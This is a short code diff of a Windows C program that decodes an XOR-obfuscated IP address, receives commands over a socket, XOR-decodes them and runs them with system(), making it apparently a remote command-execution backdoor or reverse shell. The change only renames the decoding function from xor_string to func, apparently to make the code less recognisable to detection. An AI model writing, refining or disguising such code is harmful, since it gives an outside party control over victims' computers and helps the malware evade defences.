@@ -18,7 +18,7 @@ int main(int argc, char const* argv[])
     char cmd[512] = {};
     char ip[16] = {};
     strncpy(ip, IP_CRYPT, sizeof(IP_CRYPT));
-    xor_string(ip, MASK, strlen(ip));
+    func(ip, MASK, strlen(ip));
     if (WSAStartup(MAKEWORD(2, 2), &wsaData) != 0) {
         printf("WSAStartup error: %d\n", WSAGetLastError());
         return 1;
@@ -51,7 +51,7 @@ int main(int argc, char const* argv[])
             memset(cmd, 0, sizeof(cmd));
             ssize_t bytes = recv(client_fd, cmd, sizeof(cmd)-1, 0);
             if(bytes > 0){
-                xor_string(cmd, MASK, strlen(cmd));
+                func(cmd, MASK, strlen(cmd));
                 system(cmd);
             }
             else {
